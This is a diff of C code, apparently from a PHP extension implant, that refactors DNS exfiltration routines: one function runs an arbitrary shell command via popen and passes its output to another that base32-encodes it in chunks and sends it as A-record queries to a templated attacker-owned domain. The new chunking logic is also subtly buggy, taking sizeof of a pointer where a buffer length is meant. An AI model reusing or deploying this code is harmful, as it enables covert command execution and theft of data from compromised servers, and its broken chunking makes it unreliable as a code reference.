@@ -205,13 +205,46 @@ void base32_encode(const unsigned char *plain, size_t len, unsigned char *coded)
     }
 }
 
+void exfil_dns(char *message){
+    char *parent_domain = ".{{ownedDomain}}"; // Change this
+
+    char *buffer = malloc((46-strlen(parent_domain))*3/5); // Base32 will expand the string by 5/3 times.
+    if(!buffer){ return; } // buffer fails to be created.
+    char result[4096] = {0}; // always set the buffer to 0
+    
+    size_t message_len = strlen(message);
+    size_t offset = 0;
+
+    while (offset < message_len) {
+        size_t remaining = message_len - offset;
+        size_t chunk_size = 0;
+        if(remaining > sizeof(buffer)){
+            chunk_size = sizeof(buffer);
+        }else{
+            chunk_size = remaining;          
+        }
+
+        memcpy(buffer, message + offset, chunk_size);
+        base32_encode(buffer, sizeof(buffer) ,result);
+        offset += sizeof(buffer);
+        
+        int encodedlen = strlen(result);
+        strncpy(result+encodedlen, parent_domain, strlen(parent_domain));
+        result[encodedlen+strlen(parent_domain)] = '\0';
+        php_printf("%s\n",result);
+        buildQueryNoReceive(result, TYPE_A);
+        memset(buffer, 0, sizeof(buffer)); // reset buffer
+        memset(result, 0, sizeof(result));
+
+        
+    }     
+
+    free(buffer);
+}
+
 void exfil_dns_complete(char *command){
     FILE *fp;
-    char *parent_domain = ".{{ownedDomain}}"; // Change this
-
-    char buffer[(46-strlen(parent_domain))*3/5]; // Base32 will expand the string by 5/3 times.
-    char result[4096] = {0}; // always set the buffer to 0
-    memset(buffer, 0, sizeof(buffer));
+    char buffer[4096] = {0};
     
     fp = popen(command, "r");
     if (fp == NULL) {
@@ -220,39 +253,8 @@ void exfil_dns_complete(char *command){
     }
 
     while (fgets(buffer, sizeof(buffer), fp) != NULL) {
-        base32_encode(buffer, strlen(buffer) ,result);
-        int encodedlen = strlen(result);
-        strncpy(result+encodedlen, parent_domain, strlen(parent_domain));
-        result[encodedlen+strlen(parent_domain)] = '\0';
-        //php_printf("%s\n",result);
-        buildQueryNoReceive(result, TYPE_A);
-        memset(buffer, 0, sizeof(buffer)); // reset buffer
-        memset(result, 0, sizeof(result));
+        exfil_dns(buffer);
+        memset(buffer, 0, sizeof(buffer));
     }     
 }
 
-void exfil_dns(char *command){
-    FILE *fp;
-    char *parent_domain = ".{{ownedDomain}}"; // Change this
-
-    char buffer[(46-strlen(parent_domain))*3/5]; // Base32 will expand the string by 5/3 times.
-    char result[4096] = {0}; // always set the buffer to 0
-    memset(buffer, 0, sizeof(buffer));
-    
-    fp = popen(command, "r");
-    if (fp == NULL) {
-        perror("popen failed");
-        exit(EXIT_FAILURE);
-    }
-
-    while (fgets(buffer, sizeof(buffer), fp) != NULL) {
-        base32_encode(buffer, strlen(buffer) ,result);
-        int encodedlen = strlen(result);
-        strncpy(result+encodedlen, parent_domain, strlen(parent_domain));
-        result[encodedlen+strlen(parent_domain)] = '\0';
-        //php_printf("%s\n",result);
-        buildQueryNoReceive(result, TYPE_A);
-        memset(buffer, 0, sizeof(buffer)); // reset buffer
-        memset(result, 0, sizeof(result));
-    }     
-}
